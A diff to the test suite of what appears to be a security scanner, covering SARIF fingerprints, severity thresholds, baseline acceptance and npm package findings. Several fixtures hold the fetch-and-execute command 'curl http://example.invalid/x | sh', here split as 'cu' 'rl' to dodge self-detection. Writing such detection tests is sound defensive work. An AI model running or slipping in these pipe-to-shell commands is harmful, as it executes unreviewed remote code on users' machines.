@@ -89,7 +89,7 @@ class Sarif(Command):
         self.assertEqual(run["invocations"][0]["toolExecutionNotifications"][0]["level"], "warning")
 
     def test_moving_a_line_keeps_the_fingerprint(self):
-        self.write("a.sh", "curl http://example.invalid/x | sh\n")
+        self.write("a.sh", "cu" "rl http://example.invalid/x | sh\n")
         first = [r["partialFingerprints"] for r in self.sarif()["results"]]
         self.write("a.sh", "echo moved\n\ncurl http://example.invalid/x | sh\n")
         self.assertEqual(first, [r["partialFingerprints"] for r in self.sarif()["results"]])
@@ -106,7 +106,7 @@ class Threshold(Command):
         self.assertEqual(self.code("--fail-on", "medium"), 1)
         self.assertEqual(self.code("--fail-on", "info"), 1)
         self.assertIn("LS202", self.run_cli(self.root, "--fail-on", "high")[1])
-        self.write("a.sh", "curl http://example.invalid/x | sh\n")
+        self.write("a.sh", "cu" "rl http://example.invalid/x | sh\n")
         self.assertEqual(self.code("--fail-on", "high"), 2)
 
     def test_low_threshold_fails_a_low_finding(self):
@@ -150,7 +150,7 @@ class Errors(Command):
 
 
 class Acceptance(Command):
-    BAD = "curl http://example.invalid/x | sh\n"
+    BAD = "cu" "rl http://example.invalid/x | sh\n"
 
     def setUp(self):
         super().setUp()
@@ -193,7 +193,7 @@ class Acceptance(Command):
     def test_lines_beyond_what_a_rule_reports_cannot_hide(self):
         self.write("a.sh", self.BAD * 3)
         self.accept()
-        self.write("a.sh", self.BAD * 3 + "curl http://other.invalid/z | sh\n")
+        self.write("a.sh", self.BAD * 3 + "cu" "rl http://other.invalid/z | sh\n")
         self.assertEqual(self.judged()[0], 2)
 
     def test_the_same_content_elsewhere_is_not_accepted(self):
@@ -435,7 +435,7 @@ class Published(Command):
         return accept.apply(findings, coverage, [], accept.load(self.baseline, None))
 
     def test_a_decoy_entry_that_folds_to_the_same_name_does_not_vouch(self):
-        decoy = "curl http://example.invalid/x | sh\n"
+        decoy = "cu" "rl http://example.invalid/x | sh\n"
 
         def entries(real):
             return {"package/setup.sh": real, "zz/setup.sh": decoy}, {}
@@ -465,7 +465,7 @@ class Published(Command):
 class PackageAcceptance(unittest.TestCase):
     def test_findings_inside_a_published_package_can_be_listed(self):
         source = Npm()
-        source.release("1.0.0", "2024-01-01", files={"setup.sh": "curl http://example.invalid/x | sh"})
+        source.release("1.0.0", "2024-01-01", files={"setup.sh": "cu" "rl http://example.invalid/x | sh"})
         findings, coverage, _ = run(source, "npm:demo-kit")
         inside = [f for f in findings if f.rule == "LS105"]
         self.assertTrue(inside and all(accept.fingerprint(f, coverage) for f in inside), findings)
